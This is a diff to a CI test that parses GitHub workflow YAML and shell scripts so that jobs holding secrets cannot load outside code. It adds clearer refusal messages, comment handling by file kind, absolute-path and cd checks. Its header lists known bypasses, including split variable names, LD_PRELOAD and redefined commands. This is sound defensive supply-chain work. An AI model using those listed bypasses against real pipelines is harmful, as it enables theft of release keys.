@@ -6,11 +6,59 @@
 // and no dependency is added for it (#1118). So the reader follows the shape these files are written in, and refuses a
 // workflow it cannot follow, naming the line, rather than read less of it than GitHub would.
 //
-// The rule: this test is never weaker than it was. main's test before #1118 is kept whole below as the floor (FLOOR),
-// its regular expressions over a job's whole text and over the whole text of every script it finds included, changed
-// only so that a comment at column 0 no longer ends a job. It runs on the real files and on every planted fault beside
-// the structured reading, and a change that either refuses fails. Each planted fault below must be caught for the fault
-// it names, not by an unrelated refusal. Never weaken the floor to make the two agree.
+// So every workflow is written in the shapes the reader reads, and each refusal names the line and ends with the shape
+// to write instead (#1136; docs/development.md, CI).
+//
+// The rule: this test is never weaker than it was. main's test before #1118 is kept below as the floor (FLOOR): every
+// check it made of the files, its regular expressions over a job's whole text and over the whole text of every script
+// it finds included, changed only so that a comment at column 0 no longer ends a job. Left out are its four unit tests
+// on fixed strings (of readPermissions, jobs, namesSecrets and withScripts), which hold no file to anything; the same
+// functions here have unit tests of their own that ask more, so nothing is lost. The floor runs on the real files and on
+// every planted fault beside the structured reading, and a change that either refuses fails. Each planted fault below
+// must be caught for the fault it names, not by an unrelated refusal. Never weaken the floor to make the two agree.
+//
+// What the jobs that hold a key (any job given a secret or an environment, in any workflow) are held to, beyond
+// release.yml's own checks: only the actions on KEY_HOLDER_ACTIONS, by name and commit; nothing in the job, its
+// workflow or a script it runs that sets or writes GITHUB_ENV, GITHUB_PATH, BASH_ENV, ENV or NODE_OPTIONS (LOADS_CODE
+// says how each is matched); no workflow's own defaults:; and every script they run followed, as `follow` does, or the
+// test fails. No workflow may name a secret outside its jobs (its own env:, wherever it stands), which would give it to
+// every job. Comments are told by the file's kind (commentLines): only `#` in shell, so `//usr/bin/env` is a command;
+// and a file run directly with no `#!` is shell, whatever its name, as the shell that runs it reads it.
+//
+// Still not caught, by this reading or the floor:
+// - What an allowed action is given: its `with:` inputs (checkout's `repository:` and `ref:`, setup-node's `mirror:`)
+//   are not held, only its name and commit. Nor a key-holding job's `container:` or `services:`, nor a job whose only
+//   key is a token that can write (release.yml's draft, rerun.yml, issue-labels.yml): none is counted as holding one.
+// - A module that works out a program's name or its arguments as it runs (`execFileSync(tool, args)` with `tool` built
+//   from strings), or a program at an absolute path given to child_process: neither reading sees the name. A module's
+//   text is searched for package tools and for the names above, and refused if it loads a module by a name it does not
+//   spell; check-release-build.mts starts its programs this way, after the keys are gone.
+// - A program the job made, run from one of the system's folders (SYSTEM_FOLDERS, less the ones macOS links to the
+//   data volume), which a job with sudo could write; one found through the script's own PATH (`PATH=/tmp:$PATH t`); or
+//   one reached by `find -exec`, an alias or another program this reader does not know and the floor's search of the
+//   text does not find.
+// - A name of LOADS_CODE spelt in pieces: put together as the script runs (`process.env["BASH_" + "ENV"]`, `${!name}`),
+//   split by quotes or a backslash (`BA""SH_ENV`, `E\NV=`), or carried onto the next line by a `\` and a line break;
+//   `ENV` set by `select` or `getopts`, `Reflect.set`, or a JavaScript shorthand `{ ENV }`. Other variables that make a
+//   program load code (DYLD_INSERT_LIBRARIES, LD_PRELOAD, ZDOTDIR, PERL5OPT, PYTHONSTARTUP), and a file a shell reads by
+//   itself (~/.zshenv, ~/.bashrc) written by an earlier step. A line that names `ENV:` only in text is refused too.
+// - The copy of KEY_HOLDER_COPIES, if something not named in its step's words put a file in its place before it runs
+//   (a name spelt in pieces, as above).
+// - `GIT_*` names (GIT_DIR and the like) in the `changes` job's own `env:`, which would point its step's `git` elsewhere.
+// - An earlier step of the `changes` job changing git's state (`git replace`), so that `HEAD^1:` names another file.
+// - A `/*` inside a JavaScript template literal, which makes the reader take a later line starting `*` for a comment.
+// - Folders macOS links to the data volume, as read from one macOS version's /usr/share/firmlinks (DATA_FOLDERS).
+// - A `cd` before a relative path: a script's paths are read from the folder its step runs in, not from where an
+//   earlier `cd` of the same script left it. The script's own folder from `$0` after a `cd` (or a `.` or `source`) is
+//   refused.
+// - The removal step's commands redefined in it (`rm() { :; }`, `exit() { :; }`, an alias): its commands are read as
+//   commands, but what they would call is not.
+// - Shell this reader does not know and reads as something else, though it refuses what it can tell it cannot read (a
+//   `case` inside `$( … )` at a command's start, a `(` right after a word: zsh's glob qualifiers, extended globs,
+//   `=( … )`): a `case` after `then`, `do` or `{` inside `$( … )`, a glob qualifier inside an array's elements
+//   (`X=(*(e:…:))`), zsh's other expansions, an alias, a command that runs only on some branch of an `if`.
+// - GitHub's own handling of the shapes refused here is inferred from YAML and the runner's parser, not tried; nor
+//   whether it takes a step's or a job's `env:` written as one expression, which would set a name from a value.
 import assert from 'node:assert/strict';
 import { readdirSync, readFileSync } from 'node:fs';
 import { join, posix } from 'node:path';
@@ -96,6 +144,9 @@ function structuralLines(text) {
 // hold no key.
 const FLAT_FLOW = /^\[\s*(?:(?:[\w.*/-]+|"[^"\\]*"|'[^']*')\s*(?:,\s*(?:[\w.*/-]+|"[^"\\]*"|'[^']*')\s*)*)?\]$/;
 
+/** The shape to write a long value in, which every refusal of one names. */
+const BLOCK = 'a block: `key: >-` (or `|` for a script), with its text on the lines below, indented deeper than the key';
+
 /** Why a line outside a block scalar's text is not one of the shapes this reader knows, or null when it is: a plain key
  * (`key:` or `- key:`, one space after the dash) with no value, a block (`|`, `>`), `{}`, a flat flow sequence, a quoted
  * value closed on its line, or a plain value; or a plain list item. Refused: a quoted or explicit key, a space before a
@@ -105,16 +156,21 @@ function shapeFault(line) {
 	const text = bare(line);
 	const key = /^ *(?:- )?[A-Za-z_][\w.-]*:(?: +(.*))?$/.exec(text);
 	const item = key ? null : /^ *- ([^\s-].*)$/.exec(text);
-	if (!key && !item) return 'a line this reader does not follow: a key quoted, explicit or with a space before its colon, a list item spaced another way, or a value carried on from the line above';
+	if (!key && !item) {
+		return 'a line this reader does not follow: a key quoted, explicit or with a space before its colon, a list item spaced another way, or a value carried on from the line above; '
+			+ `write \`key: value\` with a plain key and one space after its colon, a list item as \`- value\`, and a value too long for one line (an \`if:\` among them) as ${BLOCK}`;
+	}
 	const value = (key ? key[1] : item[1]) ?? '';
-	if (item && /^[?:]|: |:$/.test(value)) return 'a list item this reader does not follow: a key quoted, explicit or with a space before its colon';
+	// A flow mapping first: `- { os: x }` is one, not a key quoted or spaced another way (#1136).
+	if (item && value.startsWith('{')) return `a list item written as a flow mapping (- { … }), which this reader does not follow; write it as \`- key: value\` with its other keys on the lines below, lined up with the first`;
+	if (item && /^[?:]|: |:$/.test(value)) return 'a list item this reader does not follow: a key quoted, explicit or with a space before its colon; write it as `- key: value`, with a plain key and one space after its colon, and its other keys on the lines below, lined up with the first';
 	if (value === '' || value === '{}' || /^[|>][-+0-9]*$/.test(value)) return null;
-	if (value.startsWith('[')) return FLAT_FLOW.test(value) ? null : 'a flow sequence this reader does not follow: nested, holding a mapping, or over several lines';
-	if (value.startsWith('{')) return 'a flow mapping, which this reader does not follow';
-	if (/^[&*!?%@`|>]/.test(value)) return 'an anchor, an alias, a tag or an indicator this reader does not follow';
-	if (value.startsWith('"')) return /^"(?:[^"\\]|\\.)*"$/.test(value) ? null : 'a quoted value over several lines or with more after it';
-	if (value.startsWith("'")) return /^'(?:[^']|'')*'$/.test(value) ? null : 'a quoted value over several lines or with more after it';
-	if (/: |:$/.test(value)) return 'a plain value holding ": ", which YAML does not take';
+	if (value.startsWith('[')) return FLAT_FLOW.test(value) ? null : 'a flow sequence this reader does not follow: nested, holding a mapping, or over several lines; write the list as a block, one `- item` per line below its key';
+	if (value.startsWith('{')) return 'a flow mapping ({ … }), which this reader does not follow; write it as a block, one `key: value` per line below its key, indented two spaces deeper (`with:`, then `  node-version: 26` below it)';
+	if (/^[&*!?%@`|>]/.test(value)) return 'an anchor, an alias, a tag or an indicator this reader does not follow; write the value out in full where it is used, and quote a value that starts with one of & * ! ? % @ ` | >';
+	if (value.startsWith('"')) return /^"(?:[^"\\]|\\.)*"$/.test(value) ? null : `a quoted value over several lines or with more after it; close the quote on the same line, or write the value as ${BLOCK}`;
+	if (value.startsWith("'")) return /^'(?:[^']|'')*'$/.test(value) ? null : `a quoted value over several lines or with more after it; close the quote on the same line, or write the value as ${BLOCK}`;
+	if (/: |:$/.test(value)) return `a plain value holding ": ", which YAML does not take; quote the value, or write it as ${BLOCK}`;
 	return null;
 }
 
@@ -135,36 +191,39 @@ const anchors = text =>
 function readJobs(text) {
 	const lines = text.split('\n');
 	const faults = [];
-	const fault = (number, why) => faults.push(`line ${number}: ${why}: ${lines[number - 1].trim()}`);
+	// The line, then why it is refused, ending with the shape to write instead (#1136).
+	const fault = (number, why) => faults.push(`line ${number}: ${lines[number - 1].trim()}: ${why}`);
 	// YAML also breaks lines at a lone CR, U+0085, U+2028 and U+2029, where this reader would see none (#1118).
 	lines.forEach((line, i) => {
-		if (/[\r\u0085\u2028\u2029]/.test(line)) fault(i + 1, 'a line break other than LF (CR, U+0085, U+2028 or U+2029), which this reader does not follow');
+		if (/[\r\u0085\u2028\u2029]/.test(line)) fault(i + 1, 'a line break other than LF (CR, U+0085, U+2028 or U+2029), which this reader does not follow; save the file with LF line ends only');
 	});
 	const structural = structuralLines(text).filter(({ line }) => line.trim() !== '');
 	for (const { line, number } of structural) {
-		if (/^\s*/.exec(line)[0].includes('\t')) fault(number, 'indented with a tab, which YAML does not take and this reader cannot measure');
+		if (/^\s*/.exec(line)[0].includes('\t')) fault(number, 'indented with a tab, which YAML does not take and this reader cannot measure; indent with spaces');
 		else if (!line.trimStart().startsWith('#')) {
 			const why = shapeFault(line);
 			if (why) fault(number, why);
 		}
 	}
-	for (const anchor of anchors(text)) faults.push(`line ${anchor}: a YAML anchor or alias`);
+	for (const anchor of anchors(text)) faults.push(`line ${anchor}: a YAML anchor or alias; write the value out in full where it is used`);
 	// The top level: plain keys, each once. Not a second document, a directive, a quoted or explicit key.
 	const top = structural.filter(({ line }) => /^\S/.test(line) && !line.startsWith('#'));
 	const keys = new Set();
 	for (const { line, number } of top) {
 		const key = /^([\w-]+):(?:\s|$)/.exec(line)?.[1];
-		if (!key) fault(number, 'a line at the top level this reader does not follow (a second document, a directive, a quoted or explicit key)');
-		else if (keys.has(key)) fault(number, `${key} given twice`);
+		if (!key) fault(number, 'a line at the top level this reader does not follow (a second document, a directive, a quoted or explicit key); write each top-level key once, plain, at column 0, as `key:`, all in one document');
+		else if (keys.has(key)) fault(number, `${key} given twice; give each top-level key once, with all it holds below it`);
 		else keys.add(key);
 	}
 	const found = new Map();
 	const start = top.find(({ line }) => /^jobs:/.test(line));
-	if (!start) return { faults: [...faults, 'no jobs: at the top level'], found, outside: text };
-	if (!/^jobs:\s*(#.*)?$/.test(start.line)) fault(start.number, 'jobs written on one line');
+	if (!start) return { faults: [...faults, 'no jobs: at the top level: add `jobs:` at column 0, with each job below it'], found, outside: text, around: text };
+	if (!/^jobs:\s*(#.*)?$/.test(start.line)) fault(start.number, 'jobs written on one line; write `jobs:` alone on its line, with each job below it as `  name:`');
 	const end = top.find(({ number }) => number > start.number)?.number ?? lines.length + 1;
 	// Every line not in the jobs, top-level keys after them included.
 	const outside = lines.filter((_, i) => i + 1 < start.number || i + 1 >= end).join('\n');
+	// The same, each line where it stands in the file, the jobs' lines left empty.
+	const around = lines.map((line, i) => (i + 1 < start.number || i + 1 >= end ? line : '')).join('\n');
 	let current = null;
 	let key = null;
 	let firstStep = false;
@@ -176,38 +235,38 @@ function readJobs(text) {
 			const name = /^ {2}([\w-]+):\s*(#.*)?$/.exec(line)?.[1];
 			key = null;
 			if (!name) {
-				fault(number, 'a job written in a form this reader does not follow (on one line, quoted, explicit)');
+				fault(number, 'a job written in a form this reader does not follow (on one line, quoted, explicit); write it as `  name:`, two spaces in, a plain name with nothing after its colon, and its keys on the lines below, four spaces in');
 				current = null;
 				continue;
 			}
-			if (found.has(name)) fault(number, `the job ${name} given twice`);
+			if (found.has(name)) fault(number, `the job ${name} given twice; give each job a name of its own`);
 			found.set(name, (current = { first: number + 1, keys: new Set() }));
 			continue;
 		}
 		const first = firstStep;
 		firstStep = false;
-		if (!current) fault(number, 'a line of jobs that belongs to no job this reader can name');
-		else if (indent < 4) fault(number, "indented less than a job's keys");
+		if (!current) fault(number, 'a line of jobs that belongs to no job this reader can name; put it under a job, `  name:`, four spaces in');
+		else if (indent < 4) fault(number, "indented less than a job's keys; indent a job's keys four spaces");
 		else if (indent === 4) {
 			key = /^ {4}([a-z][\w-]*):(?:\s|$)/.exec(line)?.[1] ?? null;
-			if (!key) fault(number, "a job's key written in a form this reader does not follow (quoted, explicit, a list item)");
-			else if (!JOB_KEYS.has(key)) fault(number, `${key}, which is no key of a job`);
-			else if (current.keys.has(key)) fault(number, `${key} given twice in one job`);
+			if (!key) fault(number, "a job's key written in a form this reader does not follow (quoted, explicit, a list item); write it as `    key:`, four spaces in, a plain key, not a list item");
+			else if (!JOB_KEYS.has(key)) fault(number, `${key}, which is no key of a job; use one of the keys GitHub takes on a job: ${[...JOB_KEYS].join(', ')}`);
+			else if (current.keys.has(key)) fault(number, `${key} given twice in one job; give each key of a job once, with all it holds below it`);
 			else current.keys.add(key);
 			if (key === 'uses' && !REUSABLE_WORKFLOWS.includes(value(line.replace(/^ {4}uses:/, '')))) {
-				fault(number, 'a job that runs a reusable workflow, which this reader does not follow');
+				fault(number, 'a job that runs a reusable workflow, which this reader does not follow; write its steps in this workflow, or add the called workflow to REUSABLE_WORKFLOWS together with a reading of it');
 			}
 			firstStep = key === 'steps';
-		} else if (!key) fault(number, "deeper than a job's keys, which are four spaces in, with no key of the job above it");
+		} else if (!key) fault(number, "deeper than a job's keys, which are four spaces in, with no key of the job above it; put it below the key it belongs to, `    key:`");
 		else if (key === 'steps' && indent <= 8) {
 			// A step is `      - key:`, its other keys `        key:`, each a key a step has, each once.
 			const item = /^ {6}- ([a-z][\w-]*):(?: |$)/.exec(line);
 			const own = /^ {8}([a-z][\w-]*):(?: |$)/.exec(line);
 			if (item) stepKeys = new Set();
 			const name = (item ?? own)?.[1];
-			if (!name || (first && !item) || !stepKeys) fault(number, 'a step this reader does not follow: not `      - key:` with its other keys at eight spaces');
-			else if (!STEP_KEYS.has(name)) fault(number, `${name}, which is no key of a step`);
-			else if (stepKeys.has(name)) fault(number, `${name} given twice in one step`);
+			if (!name || (first && !item) || !stepKeys) fault(number, 'a step this reader does not follow: not `      - key:` with its other keys at eight spaces; write a step as `      - name: …` (six spaces, a dash, one space, a plain key) with its other keys on the lines below, eight spaces in, each `key: value`');
+			else if (!STEP_KEYS.has(name)) fault(number, `${name}, which is no key of a step; use one of the keys GitHub takes on a step: ${[...STEP_KEYS].join(', ')}`);
+			else if (stepKeys.has(name)) fault(number, `${name} given twice in one step; give each key of a step once`);
 			else stepKeys.add(name);
 		}
 	}
@@ -217,7 +276,7 @@ function readJobs(text) {
 		const next = starts.find(line => line > job.first - 1);
 		job.body = lines.slice(job.first - 1, next - 1);
 	}
-	return { faults, found, outside };
+	return { faults, found, outside, around };
 }
 
 /** The jobs of a workflow: each job's own text, `needs`, `permissions` (an object of scope to access, or null when the
@@ -343,8 +402,38 @@ const PACKAGE_TOOLS = /(?<![\w.-])(?:npm|npx|yarn|pnpm|pnpx|bun|bunx|node-gyp|co
 const withScripts = code =>
 	(code.match(PACKAGE_TOOLS) ?? []).filter(command => !/^npm\s+ci\b(?=[^\n]*\s--ignore-scripts(?:=true)?(?![=\w-]))/.test(command));
 
-/** A script's text without its whole-line comments (`#`, `//`, ` * `), which run nothing. */
-const codeOf = text => text.split('\n').filter(line => !/^\s*(#|\/\/|\/?\*)/.test(line)).join('\n');
+// The files whose comments are `//` and `/* … */`: JavaScript, TypeScript and Swift. In any other (shell, a workflow's
+// text, Python) only `#` starts one: `//usr/bin/env npm install` is a command in shell (#1136).
+const SLASH_COMMENTS = /\.(?:mjs|mts|cjs|cts|js|ts|swift)$/;
+
+/** Whether each line of `text` is a whole-line comment, which runs nothing. With `slashes`, a line starting `//`, one
+ * starting `/*` with nothing after its `*\/`, a line starting `*` inside such a comment, and a first line `#!`;
+ * otherwise a line starting `#`. Never more lines than the rule before #1136 (any line starting `#`, `//`, `/*` or `*`),
+ * so a reading that used that rule is never weakened by this one. */
+function commentLines(text, slashes) {
+	let block = false;
+	return text.split('\n').map((line, i) => {
+		const t = line.trimStart();
+		if (!slashes) return t.startsWith('#');
+		if (i === 0 && t.startsWith('#!')) return true;
+		if (t.startsWith('//')) return true;
+		const opens = !block && t.startsWith('/*');
+		if (!opens && !block) return false;
+		const close = t.indexOf('*/', opens ? 2 : 0);
+		if (close < 0) {
+			block = true;
+			return opens || t.startsWith('*');
+		}
+		block = false;
+		return (opens || t.startsWith('*')) && t.slice(close + 2).trim() === '';
+	});
+}
+
+/** A script's text without its whole-line comments, which run nothing, by its kind (`commentLines`). */
+const codeOf = (text, slashes) => {
+	const comments = commentLines(text, slashes);
+	return text.split('\n').filter((_, i) => !comments[i]).join('\n');
+};
 
 // ---------------------------------------------------------------------------------------------------------------------
 // Reading shell code, closely enough to find every script of the repository it runs (#1118).
@@ -529,7 +618,18 @@ function readShell(code) {
 			}
 			i = word(i, limit);
 			if (i === at) fail(at, `a character this reader does not follow: ${c}`);
-			tokens.push({ type: 'word', text: code.slice(at, i), at });
+			const text = code.slice(at, i);
+			// #1136: what this reader would read as something else, refused rather than guessed. A case's patterns end in
+			// `)`, which inside `$( … )` it would take for the substitution's end.
+			if (closer === ')' && !data && text === 'case' && (tokens.length === 0 || tokens.at(-1).type === 'separator')) {
+				fail(at, 'a case inside $( … ) or <( … ), whose patterns this reader would take for its end: put the case in a function and call that inside $( … )');
+			}
+			// A `(` right after a word, as in a function's `name()`, is otherwise a zsh glob qualifier (`*(e:…:)` runs code),
+			// an extended glob (`@(a|b)`, `!(x)`) or zsh's `=( … )`, which this reader would take for a subshell.
+			if (!data && code[i] === '(' && !/^\(\s*\)/.test(code.slice(i, i + 16))) {
+				fail(i, `a ( right after ${text}: a zsh glob qualifier, an extended glob or zsh's =( … ), which this reader cannot read: name the files outright, or test them in an if`);
+			}
+			tokens.push({ type: 'word', text, at });
 		}
 		if (closer) fail(start, 'a substitution that is never closed');
 		if (documents.length) fail(documents[0].redirect.at, `a here-document that never reaches its ${documents[0].delimiter}`);
@@ -537,6 +637,59 @@ function readShell(code) {
 	}
 	unit(0, null);
 	return units;
+}
+
+/** The folders a script may run a program from by its absolute path: the system's own, which a job does not make. */
+const SYSTEM_FOLDERS = ['/bin/', '/sbin/', '/usr/bin/', '/usr/sbin/', '/usr/libexec/', '/System/Library/'];
+/** Folders inside those that macOS firmlinks to the writable data volume (/usr/share/firmlinks), not the system's own:
+ * matched in any letter case, as macOS's file system is (#1136). `/System/Volumes/Data`, the data volume, is not under
+ * SYSTEM_FOLDERS at all. */
+const DATA_FOLDERS = [
+	'/usr/libexec/cups/', '/System/Library/Caches/', '/System/Library/Assets/', '/System/Library/PreinstalledAssets/', '/System/Library/AssetsV2/',
+	'/System/Library/PreinstalledAssetsV2/', '/System/Library/CoreServices/CoreTypes.bundle/Contents/Library/', '/System/Library/Speech/',
+].map(folder => folder.toLowerCase());
+/** Whether a program at the absolute path `name` is the system's own. */
+const systemProgram = name => {
+	const path = posix.normalize(name);
+	return SYSTEM_FOLDERS.some(folder => path.startsWith(folder)) && !DATA_FOLDERS.some(folder => `${path.toLowerCase()}/`.startsWith(folder));
+};
+
+/** Commands that change the shell's folder. */
+const CHANGES_FOLDER = new Set(['cd', 'pushd', 'popd', 'chdir', 'source']);
+
+/** Where each function of shell code is written, as [from, to] offsets of the code: from its name to the end of its
+ * body (`f() { … }`, `function f { … }`, a body in parentheses too). A body this reading cannot find the end of runs to
+ * the end of the code. */
+function functionBodies(units) {
+	const bodies = [];
+	for (const { tokens, data } of units) {
+		if (data) continue;
+		for (let i = 0; i < tokens.length; i++) {
+			const t = tokens[i];
+			let j;
+			if (t.type === 'word' && t.text === 'function' && tokens[i + 1]?.type === 'word') {
+				j = i + 2;
+				if (tokens[j]?.text === '(' && tokens[j + 1]?.text === ')') j += 2;
+			} else if (t.type === 'word' && tokens[i + 1]?.type === 'separator' && tokens[i + 1].text === '(' && tokens[i + 2]?.type === 'separator' && tokens[i + 2].text === ')') {
+				j = i + 3;
+			} else continue;
+			while (tokens[j]?.type === 'separator' && tokens[j].text === '\n') j++;
+			const open = tokens[j]?.text;
+			const close = { '{': '}', '(': ')' }[open];
+			let to = Infinity;
+			if (close) {
+				for (let depth = 0; j < tokens.length; j++) {
+					if (tokens[j].text === open) depth++;
+					else if (tokens[j].text === close && --depth === 0) {
+						to = tokens[j].at;
+						break;
+					}
+				}
+			}
+			bodies.push([t.at, to]);
+		}
+	}
+	return bodies;
 }
 
 // `time` is not among them: it is read as a command that runs the one after its options (`time -p ./x`), as WRAPPERS says.
@@ -609,10 +762,11 @@ function commandsOf(tokens) {
 function resolveWord(text, vars, depth = 0, self = null) {
 	if (depth > 8) return null;
 	if (self) {
-		for (const form of ['$(dirname "$0")', '$(dirname $0)', '${0%/*}', ...(self.zsh ? ['${0:A:h}'] : [])]) {
-			text = text.split(form).join(`${SELF}${self.folder}`);
-		}
+		// Where the shell has left the script's folder (`moved`, #1136), none is the folder written here, and only
+		// `${0:A:h}`, absolute once expanded, is taken from a variable given it before.
 	}
+	// Worked out only where the shell expands them, outside single quotes, which keep `${0:A:h}` as typed (#1136).
+	const forms = !self ? [] : self.moved ? (depth > 0 && self.zsh ? ['${0:A:h}'] : []) : ['$(dirname "$0")', '$(dirname $0)', '${0%/*}', ...(self.zsh ? ['${0:A:h}'] : [])];
 	let out = '';
 	let quoted = false;
 	for (let i = 0; i < text.length; ) {
@@ -630,6 +784,10 @@ function resolveWord(text, vars, depth = 0, self = null) {
 			else i++;
 			out += text[i] ?? '';
 			i++;
+		} else if (c === '$' && forms.some(form => text.startsWith(form, i))) {
+			const form = forms.find(form => text.startsWith(form, i));
+			out += `${SELF}${self.folder}`;
+			i += form.length;
 		} else if (c === '$') {
 			const m = /^\$(?:\{([A-Za-z_]\w*)\}|([A-Za-z_]\w*))/.exec(text.slice(i));
 			const found = m && lookup(m[1] ?? m[2], vars, depth, self);
@@ -733,7 +891,8 @@ function follow(sources, readScript) {
 			state.faults.push(`${file}:${lineAt(error.at ?? 0)}: this check cannot read the shell code here: ${error.message}`);
 			return;
 		}
-		const commands = units.filter(unit => !unit.data).flatMap(unit => commandsOf(unit.tokens));
+		// Whether each command is in a substitution, a subshell of its own that cannot change this shell's folder.
+		const commands = units.filter(unit => !unit.data).flatMap(unit => commandsOf(unit.tokens).map(c => Object.assign(c, { sub: unit !== units[0] })));
 		const vars = new Map([...inherited].map(([name, values]) => [name, new Set(values)]));
 		const assign = text => {
 			const m = /^([A-Za-z_]\w*)(?:\[[^\]]*\])?\+?=([\s\S]*)$/.exec(text);
@@ -746,13 +905,41 @@ function follow(sources, readScript) {
 			c.start = k;
 			if (DECLARERS.has(c.words[k]?.text)) c.words.slice(k + 1).forEach(w => assign(w.text));
 		}
+		// Where the shell is no longer in the folder the script started in (#1136): after the end of its first `cd` (or
+		// pushd, popd, chdir: any command that names one, in a subshell `( … )` too, but not in a `$( … )`), anywhere in a function of a script that has
+		// one, since a function runs when it is called, and everywhere in a script sourced or a trap set after one.
+		const endOf = c => Math.max(c.at, ...[...c.words, ...c.redirects.map(r => r.target).filter(Boolean)].map(w => w.at + w.text.length));
+		// The words as the shell passes them (`"cd"`, `\\cd`, `$CD`), and a `.` or `source`, since the script it reads can
+		// change the folder for this one (#1136).
+		const said = w => (w ? (resolveWord(w.text, vars) ?? w.text) : null);
+		const cds = commands.filter(c => {
+			if (c.sub) return false;
+			const words = c.words.slice(c.start).map(said);
+			if (words.some(word => CHANGES_FOLDER.has(word)) || words[0] === '.' || (/^(builtin|command)$/.test(words[0]) && words[1] === '.')) return true;
+			// A trap whose code, as the shell passes it, names one of them: a DEBUG trap runs it before every command
+			// after, and any other when its signal comes (#1136).
+			return words[0] === 'trap' && /(?:^|[\s;&|(){}`'"])(?:cd|pushd|popd|chdir|source|\.)(?=[\s;&|(){}`'"]|$)/.test(words.slice(1).join(' '));
+		});
+		const firstCd = cds.length ? Math.min(...cds.map(endOf)) : Infinity;
+		const bodies = functionBodies(units);
+		const moved = at => Boolean(self?.moved) || (cds.length > 0 && (at >= firstCd || bodies.some(([from, to]) => at >= from && at <= to)));
+		const selfAt = at => (self && moved(at) ? { ...self, moved: true } : self);
 		for (const c of commands) run(c);
 
 		function run(c) {
-			const end = Math.max(c.at, ...[...c.words, ...c.redirects.map(r => r.target).filter(Boolean)].map(w => w.at + w.text.length));
+			const end = endOf(c);
 			const where = `${file}:${lineAt(c.at)}: ${code.slice(c.at, end).replace(/\s+/g, ' ').slice(0, 120)}`;
 			const fault = why => state.faults.push(`${where}: ${why}`);
-			const literal = w => (w ? resolveWord(w.text, vars, 0, self) : null);
+			const literal = w => (w ? resolveWord(w.text, vars, 0, selfAt(w.at)) : null);
+			// The script's folder from `$0`, after the shell has left it: a relative `$0` names another file there.
+			for (const w of c.words) {
+				// An assignment's value, as the shell expands it there.
+				const text = w.text.replace(/^[A-Za-z_]\w*(?:\[[^\]]*\])?\+?=/, '');
+				if (!self || !moved(w.at) || resolveWord(text, vars, 0, selfAt(w.at)) !== null || resolveWord(text, vars, 0, { ...self, moved: false }) === null) continue;
+				return fault(
+					'the script\'s own folder from $0 after a cd (or in a function, or a trap, of a script with a cd, or in a script sourced after one), where a relative $0 names another file: take the folder before the first cd, absolute, into a variable (in zsh D="${0:A:h}") and use "$D"',
+				);
+			}
 			let viaXargs = false;
 			const stdin = name =>
 				fault(
@@ -765,12 +952,17 @@ function follow(sources, readScript) {
 			while (k < c.words.length) {
 				const name = literal(c.words[k]);
 				if (name === null) return fault('a command whose name this check cannot resolve');
+				if (name.startsWith('=')) return fault("a command written with = first, which zsh replaces with a program's path from PATH: name the program without the =");
 				if (OUTSIDE_PROGRAMS.some(o => o.file === file && o.word === c.words[k].text && o.path === name)) return;
 				// A package tool the text does not spell, which the search of the text for one would not see.
 				if (/^(?:npm|npx|yarn|pnpm|pnpx|bun|bunx|node-gyp|corepack)$/.test(name.split('/').pop()) && withScripts(c.words[k].text).length === 0) {
 					return fault(`runs ${name}, a package tool its text does not name`);
 				}
 				if (name.includes('/') && !name.startsWith('/')) return runScript(name, 'run');
+				// A program by its absolute path: only in the system's own folders, never one the job could have made (#1136).
+				if (name.startsWith('/') && !systemProgram(name)) {
+					return fault(`runs ${name}, a program at an absolute path outside the system's own folders (${SYSTEM_FOLDERS.join(', ')}), which the job could have made itself: run a script of the checkout, or a program by its name from PATH`);
+				}
 				const base = name.split('/').pop();
 				const wrapper = WRAPPERS[base];
 				if (wrapper) {
@@ -799,10 +991,12 @@ function follow(sources, readScript) {
 					continue;
 				}
 				if (base === 'eval') return fault('eval, whose code this check cannot follow');
-				if (base === '.' || base === 'source') return runScript(literal(c.words[k + 1]), 'shell', 'source');
+				if (base === '.' || base === 'source') return script(literal(c.words[k + 1]), 'shell', cwd, fault, 'source', selfAt(c.at));
 				if (base === 'trap') {
 					const action = literal(c.words[k + 1]);
-					return action === null ? fault('trap with code this check cannot resolve') : shell(file, action, cwd, lineAt(c.at), vars, self);
+					// A trap's code runs later, when the shell may have left its folder.
+					const later = self && cds.length ? { ...self, moved: true } : self;
+					return action === null ? fault('trap with code this check cannot resolve') : shell(file, action, cwd, lineAt(c.at), vars, later);
 				}
 				if (SHELLS.has(base)) {
 					let code = false;
@@ -961,6 +1155,8 @@ function follow(sources, readScript) {
 }
 
 function typeOf(path, text) {
+	// A file run directly with no `#!` line is run by the shell that runs it, whatever its name says (#1136).
+	if (!text.startsWith('#!')) return 'shell';
 	const shebang = /^#!(.*)/.exec(text)?.[1] ?? '';
 	if (/\b(?:ba|z|k|da)?sh\b/.test(shebang)) return 'shell';
 	if (/\bnode\b/.test(shebang)) return 'module';
@@ -981,16 +1177,25 @@ function closure(entry, imports, seen = new Set([entry])) {
 	return seen;
 }
 
-/** Each `run:` script of a job's steps: its code, the folder it runs in and the line of the workflow it starts on. And
- * what this check cannot follow in them, naming the line: a `run:` written another way than one line or a literal
- * block (`|`), a shell of the step's own, a working directory it cannot resolve, a local action, the job's `defaults`. */
-function runScripts(j, file) {
+/** Each `run:` script of a job's steps: its code, the folder it runs in and the line of the workflow it starts on, and
+ * each step's lines with its script. And what this check cannot follow in them, naming the line: a `run:` written
+ * another way than one line or a literal block (`|`), a shell of the step's own, a working directory it cannot resolve,
+ * a local action, the job's `defaults`. With `readDefaults`, a job's defaults written as exactly `defaults:`, `run:`,
+ * `working-directory: <folder>` give its steps their folder (relay.yml's); any other defaults are refused still.
+ * release.yml's jobs are read without it, as before #1136: none has defaults. */
+function runScripts(j, file, { readDefaults = false } = {}) {
 	const sources = [];
 	const faults = [];
+	const steps = [];
 	const line = i => j.first + i;
 	const body = j.body;
+	let folder = '.';
 	body.forEach((text, i) => {
-		if (/^ {4}defaults:/.test(text)) faults.push(`${file}:${line(i)}: ${text.trim()}: the job's defaults, which this check does not read`);
+		if (!/^ {4}defaults:/.test(text)) return;
+		const next = body.slice(i + 1).filter(other => other.trim() && !/^\s*#/.test(other));
+		const given = /^ {8}working-directory: ([\w./-]+)$/.exec(next[1] ?? '')?.[1];
+		if (readDefaults && bare(text) === '    defaults:' && next[0] === '      run:' && given && !/^ {5}/.test(next[2] ?? '')) folder = posix.normalize(given);
+		else faults.push(`${file}:${line(i)}: ${text.trim()}: the job's defaults, which this check does not read`);
 	});
 	const starts = body.flatMap((text, i) => (/^ {6}- /.test(text) ? [i] : []));
 	starts.forEach((start, n) => {
@@ -1004,12 +1209,14 @@ function runScripts(j, file) {
 		const shell = key('shell');
